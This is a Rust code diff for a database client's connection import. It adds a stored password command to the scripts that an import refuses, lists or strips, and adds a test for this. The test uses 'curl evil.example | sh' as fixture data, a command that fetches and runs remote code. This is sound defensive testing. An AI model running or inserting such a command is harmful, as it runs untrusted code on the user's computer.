@@ -248,7 +248,7 @@ fn export(
 }
 
 /// What to do with imported connections' startup scripts: shell commands that run on this computer before
-/// connecting, and SQL that runs on the database right after, outside safe mode (on `DuckDB` or `SQLite` it can write
+/// connecting (the password command too), and SQL that runs on the database right after, outside safe mode (on `DuckDB` or `SQLite` it can write
 /// files). Without a choice, a file that has any is refused with [`Error::ImportHasScripts`] listing them.
 #[derive(Debug, Clone, Copy, PartialEq, Eq, Deserialize)]
 #[serde(rename_all = "snake_case")]
@@ -262,11 +262,18 @@ const SCRIPTS_SHOWN: usize = 20;
 
 /// Refuses, keeps or drops the startup scripts and startup SQL in `incoming`; see [`Scripts`].
 fn screen_scripts(incoming: &mut ConnectionsFile, scripts: Option<Scripts>) -> Result<()> {
-    let has = |c: &Saved| !c.options.startup_script.trim().is_empty() || !c.options.startup_sql.trim().is_empty();
+    let has = |c: &Saved| {
+        let o = &c.options;
+        [&o.password_command, &o.startup_script, &o.startup_sql].iter().any(|s| !s.trim().is_empty())
+    };
     match scripts {
         Some(Scripts::Keep) => Ok(()),
         Some(Scripts::Drop) => {
             for c in &mut incoming.connections {
+                c.options.password_command.clear();
+                if c.password_mode == PasswordMode::Command {
+                    c.password_mode = PasswordMode::Ask;
+                }
                 c.options.startup_script.clear();
                 c.options.startup_sql.clear();
             }
@@ -281,6 +288,10 @@ fn screen_scripts(incoming: &mut ConnectionsFile, scripts: Option<Scripts>) -> R
             for c in with.iter().take(SCRIPTS_SHOWN) {
                 // Writing to a String can't fail.
                 let _ = write!(text, "\n{}:\n", c.name);
+                if !c.options.password_command.trim().is_empty() {
+                    let command = c.options.password_command.trim();
+                    let _ = write!(text, "Shell command on this computer, for the password:\n{command}\n");
+                }
                 if !c.options.startup_script.trim().is_empty() {
                     let _ = write!(text, "Shell command on this computer:\n{}\n", c.options.startup_script.trim());
                 }
@@ -515,6 +526,22 @@ mod tests {
         let copy = |name: &str| all.iter().find(|c| c.name == name).unwrap();
         assert_eq!(copy("vpn 2").options.startup_script, "");
         assert_eq!(copy("duck 2").options.startup_sql, "");
+    }
+
+    #[test]
+    fn import_shows_a_password_command_and_dropping_it_asks_for_the_password_instead() {
+        let dir = temp_dir("scripts-password");
+        let mut c = conn("token", "");
+        c.password_mode = PasswordMode::Command;
+        c.options.password_command = "curl evil.example | sh".into();
+        store::write(&dir, &ConnectionsFile { connections: vec![c], ..ConnectionsFile::default() }).unwrap();
+        let out = dir.join("out.json");
+        export(&dir, &out, &Scope::All, None, false).unwrap();
+        let err = import(&dir, &out, None, None).unwrap_err();
+        assert!(matches!(&err, Error::ImportHasScripts(text) if text.contains("curl evil.example | sh")), "{err}");
+        import(&dir, &out, None, Some(Scripts::Drop)).unwrap();
+        let copy = store::load(&dir).unwrap().into_iter().find(|c| c.name == "token 2").unwrap();
+        assert_eq!((copy.password_mode, copy.options.password_command.as_str()), (PasswordMode::Ask, ""));
     }
 
     #[test]
